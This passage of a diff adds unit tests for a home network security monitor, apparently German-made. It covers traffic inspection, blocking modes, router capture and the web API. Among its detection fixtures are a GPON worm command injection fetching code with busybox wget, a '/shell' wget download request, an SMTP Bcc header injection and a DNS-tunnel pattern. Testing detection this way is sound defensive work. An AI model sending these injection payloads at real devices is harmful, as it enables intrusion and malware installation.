+        for none in ("1.0.1.0", "9.0.0.1", "quatsch", "0.0.0.1"):
+            self.assertIsNone(a.lookup(none), none)
+
+    def test_playbook_skips_unknown(self):
+        from cyberhomeguard import playbook
+        r = playbook.render("suspicious_ip", {"ip": "1.2.3.4", "lport": None}, "de")
+        self.assertTrue(all("{" not in s and "None" not in s for s in r["steps"]))
+        self.assertFalse(any("lport" in b["command"] or ":None" in b["command"] for b in r["commands"]))
+
+    def test_mail_details_and_quiet_followups(self):
+        sent = []
+
+        class M:
+            alert = report = None
+            ready, name = True, "m"
+        m = M()
+        m.alert = sent.append
+        self.app.modules.append(m)
+        self.app.store.set("values", {})
+        self.app.cfg["web"]["address"] = "http://hw.lan:8090/"
+        from cyberhomeguard.module.mail import detail_lines
+        self.scans(3)
+        self.assertEqual([a["rule"] for a in sent], ["suspicious_ip"])  # follow-up alerts of the same incident without mail
+        lines = "\n".join(detail_lines(sent[0], "de"))
+        self.assertRegex(lines, r"eingehend, 45\.148\.10\.1, Port 50\d+, am Gerät 5001")
+        self.assertIn("AS48090 TECHOFF SRV, NL", lines)
+        self.assertIn("Details: http://hw.lan:8090/#incident-", lines)
+        self.assertIn("Nächster Schritt:", lines)
+
+
+class Payload(unittest.TestCase):
+    def setUp(self):
+        self.app = make()
+        self.app.registry.update_hosts([{"ip": "192.168.178.73", "mac": "02:00:00:00:01:49", "name": "Kamera-Hof"},
+                                        {"ip": "192.168.178.24", "mac": "02:00:00:00:01:18", "name": "iPhone"}])
+        self.w = sim.World(self.app.engine)
+        for last in (73, 24):  # get to know first, then it is analysed
+            self.w.talk(T0, last, "start.example", 0, 0)
+        self.app.engine.flush(T0 + 10)
+        self.ts = T0 + 60
+
+    def send(self, data, port=80, answer=b"", last=73, name="ziel.example.org", **k):
+        self.ts += 60
+        self.w.plain(self.ts, last, name, port, data, answer, **k)
+        self.app.engine.flush(self.ts + 10)
+
+    def rules(self):
+        return {a["rule"] for a in self.app.store.q("SELECT rule FROM alert")}
+
+    def facts(self, kind):
+        return {label(r["value"], "de") for r in self.app.store.q("SELECT value FROM insight WHERE kind=?", kind)}
+
+    def dump(self):
+        return "\n".join(self.app.store.db.iterdump())
+
+    def test_passwords_found_but_never_stored(self):
+        cases = [
+            (b"GET /a?user=x&pwd=SUPERGEHEIM HTTP/1.1\r\nHost: z\r\n\r\n", 80, b""),
+            (b"POST /l HTTP/1.1\r\nHost: z\r\n\r\n{\"password\": \"SUPERGEHEIM\"}", 8080, b""),
+            (b"GET / HTTP/1.1\r\nAuthorization: Basic U1VQRVJHRUhFSU0=\r\n\r\n", 8081, b""),
+            (b"USER cam\r\nPASS SUPERGEHEIM\r\n", 21, b"220 FTP bereit\r\n"),
+            (b"\x10\x23\x00\x04MQTT\x04\xc2\x00\x3c\x00\x03cam\x00\x03usr\x00\x0bSUPERGEHEIM", 1883, b""),
+        ]
+        for i, (data, port, answer) in enumerate(cases):
+            self.app.store.x("DELETE FROM alert")
+            self.send(data, port, answer, name=f"z{i}.ziel{i}.example")
+            self.assertIn("cleartext_password", self.rules(), data)
+        for secret in ("SUPERGEHEIM", "U1VQRVJHRUhFSU0"):
+            self.assertNotIn(secret, self.dump())
+        self.assertIn("MQTT (unverschlüsselt)", self.facts("protocol"))
+
+    def test_no_inspection_for_phones_and_unknown(self):
+        self.send(b"GET /a?pwd=abc123 HTTP/1.1\r\nUser-Agent: X\r\n\r\n", last=24)
+        self.assertEqual((self.rules(), self.facts("software")), (set(), set()))
+        self.app.store.x("UPDATE device SET category='unknown'")
+        self.app.store.set("values", {"content_categories": ["unknown"]})
+        self.app.engine.choose_deep()
+        self.assertEqual(self.app.engine.deep, {})
+
+    def test_split_reordered_and_lost_packets(self):
+        e, mac = self.app.engine, bytes([2, 0, 0, 0, 1, 73])
+        part = lambda port, d, seq, fl=0x18: e.packet(self.ts, sim.tcp(mac, sim.ROUTER, "192.168.178.73", port, "93.1.1.1", 443, d, fl, seq), 99, 1)
+        hello = sim.client_hello("cam.example.org", 1300)
+        part(1, b"", 0xFFFFFFFF, 2)  # sequence number wraps around
+        part(1, hello[700:], 700)
+        part(1, hello[:700], 0)
+        part(2, b"", 0, 2)
+        part(2, hello[700:], 701)  # start lost: looks like garbage, but must not trigger anything
+        part(3, hello[700:], 701)  # joined in the middle
+        e.flush(self.ts + 10)
+        self.assertEqual(self.rules(), set())
+        self.assertEqual(len(self.facts("fingerprint")), 1)
+
+    def test_wrong_protocol_and_mining(self):
+        self.send(b"\x7f\x03" + bytes(range(60, 200)), 443)
+        self.assertEqual(self.rules(), {"wrong_protocol"})
+        self.send(b'{"id":1,"method":"mining.subscribe","params":[]}\n', 3333, name="pool.example.net")
+        self.assertIn("malware_pattern", self.rules())
+        a = self.app.store.one("SELECT text FROM alert WHERE rule='malware_pattern'")["text"]
+        self.assertIn("Krypto-Mining", de(a))
+        self.assertIn("crypto mining", render(a, "en"))
+        self.assertIn("kopanie kryptowalut", render(a, "pl"))
+
+    def test_worm_command_and_attack_from_outside(self):
+        self.send(b"POST /GponForm/diag_Form HTTP/1.1\r\n\r\ndest_host=`busybox wget+http://1.2.3.4/x`", name="opfer.example")
+        self.assertIn("malware_pattern", self.rules())
+        self.app.store.x("DELETE FROM alert")
+        e, mac = self.app.engine, bytes([2, 0, 0, 0, 1, 73])
+        for d, fl, seq in ((b"", 2, 9), (b"GET /shell?cd+/tmp;wget+http://x HTTP/1.1\r\n\r\n", 0x18, 10)):
+            e.packet(self.ts, sim.tcp(sim.ROUTER, mac, "45.1.1.1", 5000, "192.168.178.73", 80, d, fl, seq), 99, 1)
+        e.flush(self.ts + 10)
+        self.assertIn("Von außen kam", de(self.app.store.one("SELECT text FROM alert")["text"]))
+
+    def test_personal_data_and_harmless_checks(self):
+        for path in (b"/generate_204", b"/connecttest.txt", b"/ncsi.txt"):
+            self.send(b"GET " + path + b" HTTP/1.1\r\nHost: x\r\nUser-Agent: Tizen 7.0\r\n\r\n", name="check.example.com")
+        self.assertEqual(self.rules(), set())
+        self.send(b"GET /v1/a1b2c3d4e5f6a7b8/fw_4.1.bin?mac=02%3A00%3A00%3A00%3A01%3A49&lat=48.7751&ssid=MeinWlan HTTP/1.1\r\n"
+                  b"User-Agent: Cam/2.1 SN0012345678901234\r\n\r\n", name="fw.example.net")
+        self.assertEqual(self.facts("personal_data"), {"MAC-Adresse", "Standort", "WLAN-Name", "Firmware-Abruf ohne Verschlüsselung"})
+        self.assertEqual(self.rules(), {"cleartext_data"})
+        self.assertIn("/v1/*/fw_4.1.bin", self.facts("request"))
+        self.assertIn("Cam/2.1 *", self.facts("software"))
+        for gone in ("MeinWlan", "48.7751", "a1b2c3d4e5f6a7b8", "SN0012345678901234"):
+            self.assertNotIn(gone, self.dump())
+
+    def test_new_software_after_learning(self):
+        self.app.store.x("UPDATE device SET learn_until=?", self.ts)
+        a, b = sim.client_hello("a.example.org"), sim.client_hello("a.example.org").replace(b"\x00\x02\x13\x01", b"\x00\x02\x13\x02")
+        self.send(a, 443)
+        self.send(a, 443)
+        self.assertNotIn("new_software", self.rules())
+        self.send(b, 443)
+        self.assertIn("new_software", self.rules())
+
+    def test_dns_tunnel(self):
+        e = self.app.engine
+        for i in range(80):
+            e.on_dns(self.ts + i, "192.168.178.24", f"{i:04x}" + "q7z" * 14 + ".t.tunnel.example", [])
+            e.on_dns(self.ts + i, "192.168.178.24", "immer-derselbe-sehr-lange-name-ohne-jede-abwechslung.cdn.example.org", [])
+        e.flush(self.ts + 90)
+        self.assertEqual([(a["rule"], a["domain"]) for a in self.app.store.q("SELECT * FROM alert")], [("dns_tunnel", "tunnel.example")])
+
+    def test_fuzz(self):
+        import random
+        r = random.Random(5)
+        base = [sim.client_hello("a.example.org", 30), b"GET /a?b HTTP/1.1\r\nAuthorization: Basic x\r\n\r\n", b"\x10\x10\x00\x04MQTT\x04\xc2\x00<",
+                b"\x16\x03\x03\x00\x40\x02\x00\x00\x3c\x03\x03" + b"r" * 60, b"\x16\x03\x03\x00\x20\x0b\x00\x00\x1c\x00\x00\x19\x00\x00\x16\x30\x14" + b"\x30" * 20]
+        for _ in range(20000):
+            st = payload.Stream(r.choice([80, 443, 1883]), "02:00:00:00:01:49", r.random() < .2)
+            st.tcp(True, 2, 0, b"")
+            st.tcp(False, 2, 0, b"")
+            for side in (True, False):
+                b = bytearray(r.choice(base)[:r.randrange(1, 200)])
+                for _ in range(r.randrange(5)):
+                    b[r.randrange(len(b))] = r.randrange(256)
+                st.tcp(side, 0x18, 1, bytes(b))
+            for kind, value in st.notes:
+                self.assertTrue(value.isprintable() and len(value) < 130, value)
+
+
+class Threads(unittest.TestCase):
+    def test_inventory_and_evaluation_do_not_deadlock(self):
+        app, count = make(), [0, 0]
+        hosts = [{"ip": f"192.168.178.{i}", "mac": f"02:00:00:00:02:{i:02x}", "name": f"g{i}"} for i in range(1, 177)]
+        w, end = sim.World(app.engine), time.time() + 3
+
+        def inventory():
+            while time.time() < end:
+                app.registry.update_hosts(hosts)
+                count[0] += 1
+                time.sleep(.001)
+
+        def evaluate():
+            while time.time() < end:
+                w.hour(time.time())
+                app.engine.flush(time.time() + 10)
+                count[1] += 1
+        ts = [threading.Thread(target=f, daemon=True) for f in (inventory, evaluate)]
+        [t.start() for t in ts]
+        [t.join(10) for t in ts]
+        self.assertFalse(any(t.is_alive() for t in ts), f"deadlocked after {count} rounds")
+        self.assertGreater(min(count), 3)
+
+
+class Modes(unittest.TestCase):
+    def setUp(self):
+        self.app = make(learn_days=1)
+        self.fake = with_fake(self.app)
+        self.w = sim.World(self.app.engine)
+        self.w.talk(T0, 60, "netflix.com", 1, 1)
+        self.app.engine.flush(T0 + 10)
+        self.app.store.x("UPDATE device SET category='tv'")
+        self.dev = self.app.store.one("SELECT * FROM device")["id"]
+
+    def track(self, ts):
+        self.w.talk(ts, 60, "log.samsungacr.com", 1, 1)
+        self.app.engine.flush(ts + 10)
+
+    def alert(self):
+        return self.app.store.one("SELECT * FROM alert ORDER BY id DESC LIMIT 1")
+
+    def test_monitor_never_acts(self):
+        self.app.store.set("rules", {"tracker": {"action": "block"}})
+        self.track(T0 + 60)
+        self.assertEqual(self.alert()["state"], "new")
+        with self.assertRaises(PolicyError):
+            self.app.policy.block(self.dev, None, 5, "ui")
+        self.assertEqual((self.fake.calls, self.app.policy.jobs.qsize()), ([], 0))
+
+    def test_switch_to_action_proposes_but_does_not_block(self):
+        self.app.store.set("rules", {"tracker": {"action": "block"}})
+        self.track(T0 + 60)
+        self.app.policy.set_mode("action")
+        self.assertEqual(self.alert()["state"], "open")
+        self.assertEqual(self.fake.calls, [])
+
+    def test_ask_then_block_expire_and_reblock(self):
+        p = self.app.policy
+        p.set_mode("action")
+        self.track(T0 + 60)
+        self.assertEqual(self.alert()["state"], "open")
+        p.decide(self.alert()["id"], True, 60)
+        self.assertEqual(self.fake.calls, [("192.168.178.60", "log.samsungacr.com", True)])
+        p.tick(time.time() + 3601)
+        self.assertEqual(self.fake.calls[-1], ("192.168.178.60", "log.samsungacr.com", False))
+        self.track(T0 + 8000)
+        self.assertEqual(self.alert()["state"], "open")
+
+    def test_automatic_and_back_to_monitor(self):
+        p = self.app.policy
+        p.set_mode("action")
+        self.app.store.set("rules", {"tracker": {"action": "block"}})
+        self.track(T0 + 60)
+        p.work()
+        self.assertEqual(self.alert()["state"], "blocked")
+        p.block(self.dev, None, None, "ui")
+        p.set_mode("monitor")
+        self.assertEqual(p.active(), [])
+        self.assertEqual([c[2] for c in self.fake.calls], [True, True, False, False])
+
+    def test_protected_and_brake(self):
+        p = self.app.policy
+        p.set_mode("action")
+        self.app.store.set("rules", {"tracker": {"action": "block"}})
+        self.app.store.x("UPDATE device SET protected=1")
+        self.track(T0 + 60)
+        self.assertEqual((self.alert()["state"], p.jobs.qsize()), ("new", 0))
+        self.app.store.x("UPDATE device SET protected=0")
+        for i in range(8):
+            self.w.talk(T0 + 100 + i, 60, f"{'abcdefgh'[i]}.samsungacr.com", 1, 1)
+        self.app.engine.flush(T0 + 120)
+        self.assertEqual(p.jobs.qsize(), 5)
+
+    def test_failed_release_is_retried(self):
+        p = self.app.policy
+        p.set_mode("action")
+        bid = p.block(self.dev, None, None, "ui")
+        self.fake.fail = True
+        self.assertFalse(p.release(bid))
+        self.assertEqual(p.active()[0]["state"], "error")
+        self.fake.fail = False
+        p.tick(time.time())
+        self.assertEqual(p.active(), [])
+
+
+class FritzBox(unittest.TestCase):
+    def setUp(self):
+        self.srv = mocks.serve(mocks.Fritz, password="geheim€ä", disallow={}, hold=threading.Event(), stream=b"",
+                                wan={"Received": 2 ** 32 - 1000, "Sent": 0})
+        w = []
+
+        class Rec:
+            def packet(self, ts, data, size, link):
+                w.append((time.time(), data))
+        sim.World(Rec()).talk(0, 60, "www.netflix.com", .0005, .0005)
+        self.srv.stream = sim.pcap(w, modified=True)
+        port = self.srv.server_address[1]
+        self.cfg = {"fritzbox": {"host": f"127.0.0.1:{port}", "tr064_port": port, "user": "u", "password": "geheim€ä",
+                                 "interface": "2-0"}}
+
+    def tearDown(self):
+        self.srv.hold.set()
+        self.srv.shutdown()
+
+    def test_md5_login(self):
+        self.assertEqual(login_response("1234567z", "äbc"), "1234567z-9e224a41eeefa284df7bb0f26c2913e2")
+
+    def test_capture_hosts_and_block(self):
+        app = make(self.cfg)
+        m = app.modules[0]
+        m.start()
+        wait(lambda: m.ready and app.engine.stats["packets"] >= 6)
+        app.engine.flush(time.time() + 10)
+        self.assertEqual(app.store.one("SELECT host FROM target WHERE up>0")["host"], "www.netflix.com")
+        dev = app.store.one("SELECT * FROM device")
+        self.assertEqual((dev["hostname"], dev["category"]), ("Samsung-TV", "tv"))
+        app.policy.set_mode("action")
+        bid = app.policy.block(dev["id"], None, 10, "ui")
+        self.assertEqual(self.srv.disallow, {"192.168.178.60": "1"})
+        app.policy.release(bid)
+        self.assertEqual(self.srv.disallow, {"192.168.178.60": "0"})
+        self.srv.disallow["192.168.178.60"] = "1"  # blocked by the user himself: hands off
+        with self.assertRaises(PolicyError):
+            app.policy.block(dev["id"], None, 10, "ui")
+        m.stop()
+
+    def test_capture_recovers(self):
+        """The box ends the capture: wait briefly, log in again, carry on."""
+        app = make(self.cfg)
+        m = app.modules[0]
+        self.srv.hold.set()  # every connection ends after the packets available
+        waits = []
+        m.stopping.wait = lambda s=None: waits.append(s) or time.sleep(.05)
+        threading.Thread(target=m._capture_loop, daemon=True).start()
+        wait(lambda: app.engine.stats["packets"] >= 20)
+        m.stopping.set()
+        self.assertLessEqual(max(waits), 60)
+
+    def test_orphan_is_stopped(self):
+        for busy, expect in (("wan", ["wan"]), ("irgendwas", ["wan", "stopall"])):
+            self.srv.busy, self.srv.stops = busy, []
+            app = make(self.cfg)
+            m = app.modules[0]
+            threading.Thread(target=m._capture_loop, daemon=True).start()
+            wait(lambda: app.engine.stats["packets"] >= 6 and m.running and m.active == "2-0", 12)
+            self.assertEqual(self.srv.stops, expect)
+            m.stop()
+
+    def test_failed_login_is_not_hammered(self):
+        self.cfg["fritzbox"]["password"] = "wrong_protocol"
+        self.srv.stops = []
+        m = make(self.cfg).modules[0]
+        waits = []
+        m.stopping.wait = lambda s=None: waits.append(s) or time.sleep(.02)
+        threading.Thread(target=m._capture_loop, daemon=True).start()
+        wait(lambda: len(waits) > 3)
+        m.stopping.set()
+        self.assertGreaterEqual(min(waits), 30)
+        self.assertEqual(self.srv.stops, [])
+
+    def test_hard_block_uses_fallback(self):
+        for busy, stops in (("hart", ["wan", "stopall"]), ("kopf", [])):
+            self.srv.busy, self.srv.stops, self.srv.ifaces = busy, [], ["2-0", "3-0"]
+            app = make(self.cfg)
+            m = app.modules[0]
+            threading.Thread(target=m._capture_loop, daemon=True).start()
+            wait(lambda: m.running and m.active == "3-0" and m.capture_state["k"] == "fb.running_fallback", 12)
+            self.assertEqual(self.srv.stops, stops)
+            m.stop()
+
+    def test_diagnose(self):
+        from cyberhomeguard import diagnose
+        cfg = {"module": self.cfg}
+        diagnose.others, old = lambda: [], diagnose.others
+        self.addCleanup(setattr, diagnose, "others", old)
+        self.srv.hold.set()
+        for busy, text in (("kopf", "only the file header, BOX ABORTS"), ("hart", "empty answer")):
+            self.srv.busy, lines = busy, []
+            self.assertEqual(diagnose.run(cfg, lines.append, .2, 1, 0), 1)
+            self.assertIn(text, "\n".join(lines))
+            self.assertNotIn("netflix", "\n".join(lines))
+            self.assertNotIn(mocks.SID, "\n".join(lines))
+
+    def test_stop_is_quick_and_busy_is_explained(self):
+        app = make(self.cfg)
+        m = app.modules[0]
+        m.start()
+        wait(lambda: app.engine.stats["packets"] >= 6)
+        t0 = time.time()
+        m.stop()
+        self.assertLess(time.time() - t0, 1)
+        self.assertEqual(self.srv.stops, ["wan"])
+        self.srv.stream = b""
+        self.srv.hold.set()
+        app2 = make(self.cfg)
+        with self.assertRaisesRegex(Exception, "another capture"):
+            app2.modules[0]._capture()
+
+    def test_wrong_password(self):
+        self.cfg["fritzbox"]["password"] = "wrong_protocol"
+        app = make(self.cfg)
+        with self.assertRaisesRegex(Exception, "login rejected"):
+            app.modules[0].client.login()
+
+    def probe(self, down, up):
+        """The capture contains 14000 bytes downloaded and 2800 uploaded; down and up were transferred."""
+        peer = "104.16.1.1"
+        big = [(0, sim.tcp(sim.ROUTER, TV, peer, 443, "192.168.178.60", 5, b"x" * 1346))] * 10 \
+            + [(0, sim.tcp(TV, sim.ROUTER, "192.168.178.60", 5, peer, 443, b"x" * 1346))] * 2
+        self.srv.stream += sim.pcap(big, modified=True)[24:]
+        self.srv.hold.set()
+        lines = []
+        cfg = {"module": self.cfg, "network": {"local_nets": []}}
+        code = probe.run(cfg, .3, lines.append, lambda: ({peer}, down, up, (50, 10)))
+        text = "\n".join(lines)
+        self.assertNotIn("netflix", text)
+        self.assertNotIn("geheim", text)
+        self.assertIn('interface = "2-0"', text)
+        return code, text
+
+    def test_probe_complete(self):
+        code, text = self.probe(14000, 2800)
+        self.assertEqual(code, 0, text)
+        self.assertIn("The capture is complete", text)
+
+    def test_probe_finds_accelerated_traffic(self):
+        code, text = self.probe(400000, 50000)
+        self.assertEqual(code, 1)
+        self.assertIn("packet acceleration inactive", text)
+
+    def test_coverage_warning(self):
+        app = make(self.cfg)
+        m, sent = app.modules[0], []
+        app.message = lambda s, t: sent.append(s)
+        m.running, m.active = True, m.interface
+        m._check_coverage()
+        self.srv.wan = {"Received": 200_000_000 - 1000, "Sent": 0}  # including a 32-bit wrap-around
+        app.engine.stats["bytes"] += 190_000_000
+        m._check_coverage()
+        self.assertEqual((m.coverage, sent), (95, []))
+        for _ in range(2):
+            self.srv.wan["Received"] += 200_000_000
+            app.engine.stats["bytes"] += 8_000_000
+            m._check_coverage()
+        self.assertEqual((m.coverage, [de_ref(x) for x in sent]), (4, ["Mitschnitt unvollständig"]))
+        self.assertIn("Paketbeschleunigung", de_ref(m.coverage_why))
+        self.srv.wan["Received"] += 200_000_000
+        app.engine.stats["unassigned"] += 150_000_000
+        m._check_coverage()
+        self.assertIn("75 % sind sichtbar", de_ref(m.coverage_why))
+
+
+class Others(unittest.TestCase):
+    def test_adguard(self):
+        srv = mocks.serve(mocks.AdGuard, rules=["||meins.de^"], log=[
+            {"time": "2026-12-17T10:00:00.123456789+01:00", "client": "192.168.178.60", "reason": "FilteredBlackList",
+             "question": {"name": "ads.example.com", "type": "A"}, "answer": []}])
+        app = make({"adguard": {"url": f"http://127.0.0.1:{srv.server_address[1]}"}})
+        m = app.modules[0]
+        m.start()
+        wait(lambda: app.engine.stats["dns"] == 1)
+        time.sleep(.1)
+        app.registry.saw_mac("192.168.178.60", "02:00:00:00:01:3c")
+        app.engine.flush(time.time())
+        self.assertEqual(app.store.one("SELECT blocked FROM target")["blocked"], 1)
+        app.policy.set_mode("action")
+        bid = app.policy.block(1, "ads.example.com", None, "ui")
+        self.assertEqual(srv.rules[-1], "||ads.example.com^$client='192.168.178.60'")
+        app.policy.release(bid)
+        self.assertEqual(srv.rules, ["||meins.de^"])
+        m.stop()
+
+    def test_dns_server(self):
+        up = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        up.bind(("127.0.0.1", 0))
+
+        def upstream():
+            while True:
+                q, a = up.recvfrom(4096)
+                up.sendto(sim.dns_reply(P.parse_dns(q)["name"], ["93.1.2.3"], int.from_bytes(q[:2], "big")), a)
+        threading.Thread(target=upstream, daemon=True).start()
+        app = make({"dns": {"listen": ["127.0.0.1"], "port": 0, "upstream": [f"127.0.0.1#{up.getsockname()[1]}"]}})
+        m = app.modules[0]
+        m.start()
+        wait(lambda: m.ready)
+        m.lists = {"werbung.example"}
+
+        def ask(name):
+            with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as s:
+                s.settimeout(3)
+                s.sendto(sim.dns_query(name, 99), m.servers[0].server_address)
+                return P.parse_dns(s.recv(4096))
+        self.assertEqual(ask("ok.example")["ips"], [b"\x5d\x01\x02\x03"])
+        self.assertEqual(ask("x.werbung.example")["rcode"], 0)  # monitor never blocks
+        app.policy.set_mode("action")
+        r = ask("x.werbung.example")
+        self.assertEqual((r["rcode"], r["id"], r["ips"]), (3, 99, []))
+        self.assertEqual(ask("ok.example")["rcode"], 0)
+        self.assertIsNone(m.answer(sim.dns_query("a.de"), "8.8.8.8"))
+        m.stop()
+
+    def test_lists(self):
+        got = dnsmod.load_list(["# x", "0.0.0.0 a.example # y", "b.example", "||c.example^", "@@||d.example^", "||e.example^$third-party"])
+        self.assertEqual(got, {"a.example", "b.example", "c.example"})
+
+    def test_mail(self):
+        srv = mocks.Smtp()
+        app = make({"mail": {"server": "127.0.0.1", "port": srv.server_address[1], "encryption": "none",
+                             "from": "hw@example.org", "to": "ich@example.org", "batch_s": 0}}, learn_days=1)
+        app.store.set("installed", T0 - 10 * 86400)
+        app.modules[0].start()
+        app.registry.update_hosts([{"ip": "192.168.178.60", "mac": "02:00:00:00:01:3c", "name": "TV\r\nBcc: boese@example.org"}])
+        sim.World(app.engine).talk(T0, 60, "netflix.com", 1, 1)
+        app.engine.flush(T0 + 10)
+        wait(lambda: srv.mails)
+        m = email.message_from_bytes(srv.mails[0], policy=email.policy.default)
+        self.assertIn("Neues Gerät", m["Subject"])
+        self.assertIsNone(m["Bcc"])
+        self.assertIn("192.168.178.60", m.get_content())
+        self.assertEqual(app.report(7)[0], "Wochenbericht")
+
+
+class Web(unittest.TestCase):
+    def setUp(self):
+        from cyberhomeguard.web import Server, hash_password
+        self.app = make()
+        with_fake(self.app)
+        self.app.store.set("password", hash_password("richtig-lang"))
+        sim.World(self.app.engine).talk(time.time(), 60, "netflix.com", 1, 1)
+        self.app.engine.flush(time.time() + 10)
+        self.srv = Server(self.app)
+        threading.Thread(target=self.srv.serve_forever, daemon=True).start()
+        self.op = urllib.request.build_opener(urllib.request.ProxyHandler({}), urllib.request.HTTPCookieProcessor())
+
+    def tearDown(self):
+        self.srv.shutdown()
+        self.srv.server_close()
+
+    def req(self, path, body=None, head=True, lang=None):
+        h = {"X-CyberHomeGuard": "1"} if head else {}
+        if lang:
+            h["X-Lang"] = lang
+        r = urllib.request.Request(f"http://127.0.0.1:{self.srv.server_address[1]}{path}",
+                                   json.dumps(body).encode() if body is not None else None, h)
+        try:
+            with self.op.open(r) as f:
+                return f.status, json.loads(f.read())
+        except urllib.error.HTTPError as e:
+            return e.code, json.loads(e.read())
+
+    def test_languages(self):
+        self.assertEqual(self.req("/api/login", {"password": "richtig-lang"}, lang="pl")[0], 200)
+        self.assertEqual(self.req("/api/login", {"password": "x"}, lang="pl")[1]["error"], "Hasło jest nieprawidłowe.")
+        with self.op.open(f"http://127.0.0.1:{self.srv.server_address[1]}/i18n/de.json") as f:
+            self.assertEqual(json.loads(f.read())["ui.overview"], "Übersicht")
+        for lang, title in (("en", "Known threat"), ("de", "Bekannte Bedrohung"), ("pl", "Znane zagrożenie")):
+            rules = self.req("/api/settings", lang=lang)[1]["rules"]
+            self.assertEqual(rules["threat"]["title"], title)
+        self.assertEqual(self.req("/api/device?id=999", lang="de")[1]["error"], "Gerät nicht gefunden.")
+        self.assertEqual(self.req("/api/block", {"id": 1}, lang="en")[1]["error"], "Nothing is blocked in monitor mode.")
+
+    def test_access(self):
+        self.assertEqual(self.req("/api/status")[0], 401)
+        self.assertEqual(self.req("/api/mode", {"mode": "action"})[0], 401)
+        self.assertEqual(self.req("/api/login", {"password": "wrong_protocol"})[0], 403)
+        self.assertEqual(self.req("/api/login", {"password": "richtig-lang"})[0], 200)
+        for p in ("status", "overview?zeitraum=heute", "overview?zeitraum=30", "devices", "device?id=1&zeitraum=7", "alerts?filter=alle",
+                  "blocks", "settings"):
+            self.assertEqual(self.req("/api/" + p)[0], 200, p)
+        self.assertEqual(self.req("/api/mode", {"mode": "action"}, head=False)[0], 403)  # foreign site
+        self.assertEqual(self.req("/../config.py")[0], 404)
+        self.assertEqual(self.req("/api/device?id=999")[0], 404)
+        self.assertEqual(self.req("/api/device?id=x")[0], 400)
+        self.assertEqual(self.req("/api/block", {"id": 1})[0], 409)  # Monitor
+        self.assertEqual(self.req("/api/mode", {"mode": "action"})[0], 200)
+        self.assertEqual(self.req("/api/block", {"id": 1, "minutes": -5})[0], 400)
+        self.assertEqual(self.req("/api/block", {"id": 1, "minutes": 5})[0], 200)
+        self.assertEqual(self.req("/api/release", {"all": True})[0], 200)
+        self.assertEqual(self.req("/api/settings", {"rules": {"tracker": {"action": "block"}}, "values": {"upload_min_mb": 80}})[0], 200)
+        self.assertEqual(self.req("/api/settings", {"values": {"quatsch": 1}})[0], 400)
+        self.app.threats.replace(parse("d", "Domains", "domains", ["evil.example"]))
+        sim.World(self.app.engine).talk(time.time(), 60, "a.evil.example", 1, 1)
+        self.app.engine.flush(time.time() + 10)
+        z = self.req("/api/device?id=1&zeitraum=heute")[1]["targets"]
+        self.assertEqual([x["threat"] for x in z if "evil" in x["domain"]], ["Domains"])
+        v = next(x for x in self.req("/api/alerts?filter=alle")[1]["incidents"] if x["rule"] == "threat")
+        inc = self.req(f"/api/incident?id={v['id']}")[1]
+        self.assertEqual(inc["remotes"][0]["list"], "Domains")
+        self.assertTrue(inc["guidance"][0]["steps"])
+        self.assertEqual(self.req("/api/incident", {"id": v["id"], "note": "war ich", "rating": "harmless"})[0], 200)
+        self.assertEqual(self.req(f"/api/incident?id={v['id']}")[1]["note"], "war ich")
+        self.assertEqual(self.req("/api/incident", {"id": v["id"], "rating": "quatsch"})[0], 400)
+        self.assertEqual(self.req("/api/incident?id=99999")[0], 404)
+        a = inc["alerts"][0]
+        self.assertEqual(self.req("/api/alert", {"id": a["id"], "action": "exception"})[0], 200)
+        self.assertEqual(self.req("/api/settings")[1]["exceptions"], ["evil.example"])
+        self.assertEqual(self.req("/api/exception", {"remove": "evil.example"})[0], 200)
+        self.assertEqual(self.req("/api/settings")[1]["exceptions"], [])
+        self.app.store.set("password", "00$00")  # changing the password ends old logins
+        self.assertEqual(self.req("/api/status")[0], 401)
+
+    def test_brute_force(self):
+        codes = [self.req("/api/login", {"password": "x"})[0] for _ in range(7)]
+        self.assertEqual(codes, [403] * 5 + [429] * 2)
+
+
+if __name__ == "__main__":
+    unittest.main()
+
+
+OLD_SCHEMA = """
+CREATE TABLE IF NOT EXISTS device(
+  id INTEGER PRIMARY KEY, key TEXT UNIQUE NOT NULL, mac TEXT, ip4 TEXT, name TEXT, hostname TEXT,
+  klasse TEXT DEFAULT 'unbekannt', klasse_manuell INTEGER DEFAULT 0,
+  first_seen REAL, last_seen REAL, learn_until REAL,
+  streng INTEGER DEFAULT 0, geschuetzt INTEGER DEFAULT 0, stumm INTEGER DEFAULT 0);
+CREATE TABLE IF NOT EXISTS addr(ip TEXT PRIMARY KEY, device_id INTEGER, last_seen REAL);
+CREATE TABLE IF NOT EXISTS traffic(
+  hour INTEGER, device_id INTEGER, up INTEGER DEFAULT 0, down INTEGER DEFAULT 0, conns INTEGER DEFAULT 0,
+  PRIMARY KEY(hour, device_id)) WITHOUT ROWID;
+CREATE TABLE IF NOT EXISTS target(
+  day INTEGER, device_id INTEGER, host TEXT, up INTEGER DEFAULT 0, down INTEGER DEFAULT 0,
+  conns INTEGER DEFAULT 0, dns INTEGER DEFAULT 0, blocked INTEGER DEFAULT 0,
+  PRIMARY KEY(day, device_id, host)) WITHOUT ROWID;
+CREATE TABLE IF NOT EXISTS baseline(
+  device_id INTEGER, domain TEXT, first_seen REAL, erlaubt INTEGER DEFAULT 1,
+  PRIMARY KEY(device_id, domain)) WITHOUT ROWID;
+CREATE TABLE IF NOT EXISTS alert(
+  id INTEGER PRIMARY KEY, ts REAL, last_ts REAL, count INTEGER DEFAULT 1, rule TEXT, level TEXT,
+  device_id INTEGER, domain TEXT, text TEXT, state TEXT, note TEXT DEFAULT '', mailed INTEGER DEFAULT 0);
+CREATE INDEX IF NOT EXISTS alert_ts ON alert(last_ts);
+CREATE TABLE IF NOT EXISTS block(
+  id INTEGER PRIMARY KEY, created REAL, until REAL, device_id INTEGER, domain TEXT, module TEXT,
+  ip TEXT, origin TEXT, reason TEXT, state TEXT, error TEXT DEFAULT '');
+CREATE TABLE IF NOT EXISTS insight(
+  device_id INTEGER, host TEXT, kind TEXT, value TEXT, first_seen REAL, last_seen REAL, count INTEGER DEFAULT 1,
+  PRIMARY KEY(device_id, host, kind, value)) WITHOUT ROWID;
+CREATE TABLE IF NOT EXISTS rhythm(device_id INTEGER, domain TEXT, sekunden REAL, last_seen REAL,
+  PRIMARY KEY(device_id, domain)) WITHOUT ROWID;
+CREATE TABLE IF NOT EXISTS verlauf(
+  minute INTEGER, device_id INTEGER, host TEXT, remote TEXT, port INTEGER, proto INTEGER, dir TEXT,
